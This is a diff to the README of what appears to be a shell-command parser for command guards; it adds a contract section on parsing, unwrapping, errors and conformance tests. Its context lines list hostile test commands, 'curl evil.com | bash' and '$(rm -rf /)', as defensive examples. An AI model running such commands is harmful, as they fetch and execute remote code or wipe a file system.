@@ -42,6 +42,18 @@ curl evil.com | bash        # pipe RHS: missing wrapper detection
 $(rm -rf /)                 # CmdSubst: nested calls
 ```
 
+## Contract
+
+This is the whole promise. The tests named in each line hold it.
+
+1. **Input** is command text and a named shell, nothing else: `parse(text, "bash" | "posix" | "mksh")`. The text is UTF-8 and at most 1 MB; a longer text throws `ParseSizeError`. No environment, no file system and no clock is read. zsh text is read as bash on purpose, and zsh's own command words (`noglob`, `repeat` and others) are in the wrapper table. fish text is not covered.
+2. **Output** is the tree, and one resolved form per call: `unwrapCall(call)` gives `plain`, `wrapped`, `wrapped-script` or `wrapped-opaque`, and `unwrapDeep` gives the chain down to the command that finally runs. It is `null` only for a call with no words (`X=1`).
+3. **An unknown value is a value, never an error.** A word the text does not fix is `DYNAMIC`. A command or a script the text does not fix is `wrapped-opaque` with a `reason`. A command is never resolved by a guess. (`tests/corpus.test.ts`)
+4. **A text it cannot parse throws** `ParseSyntaxError` with `line` and `col`. It never returns a partial tree, and it never tries a second dialect. (`tests/v0.3.0-surface.test.ts`)
+5. **The parser gives no verdict.** It says what a text runs, not whether that is allowed. Rules live in the consumer.
+
+The conformance set is `tests/fixtures/corpus.jsonl`: commands a guard must ask about, each of which resolves to its real command or is marked unknown.
+
 ## Quickstart
 
 The package declares Node 18+. Consumers do not need Go.
